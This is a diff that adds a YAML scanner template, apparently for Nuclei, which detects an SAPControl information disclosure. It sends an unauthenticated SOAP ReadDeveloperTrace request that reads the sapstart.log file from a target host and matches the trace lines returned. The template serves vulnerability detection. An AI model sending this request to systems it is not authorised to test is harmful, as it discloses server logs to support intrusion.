@@ -1,0 +1,30 @@
+id: sap-readlogfile-disclosure
+info:
+  name: SAPControl ReadDeveloperTrace Log - Disclosure
+  severity: medium
+  tags:
+  - misconfig
+  - sap
+  - sapcontrol
+  - soap
+  - log
+  - disclosure
+requests:
+- raw:
+  - "POST / HTTP/1.1\nHost: {{Hostname}}\nContent-Type: text/xml; charset=UTF-8\nSOAPAction: '\"\"'\n\n<?xml version=\"1.0\"\
+    \ encoding=\"utf-8\"?>\n<SOAP-ENV:Envelope xmlns:SOAP-ENV=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <SOAP-ENV:Header>\n\
+    \    <sapsess:Session xmlns:sapsess=\"http://www.sap.com/webas/630/soap/features/session/\">\n      <enableSession>true</enableSession>\n\
+    \    </sapsess:Session>\n  </SOAP-ENV:Header>\n  <SOAP-ENV:Body>\n    <ns1:ReadDeveloperTrace xmlns:ns1=\"urn:SAPControl\"\
+    >\n      <filename>sapstart.log</filename>\n    </ns1:ReadDeveloperTrace>\n  </SOAP-ENV:Body>\n</SOAP-ENV:Envelope>\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - ReadDeveloperTraceResponse
+    - <lines>
+    - <item>
+  - type: status
+    status:
+    - 200
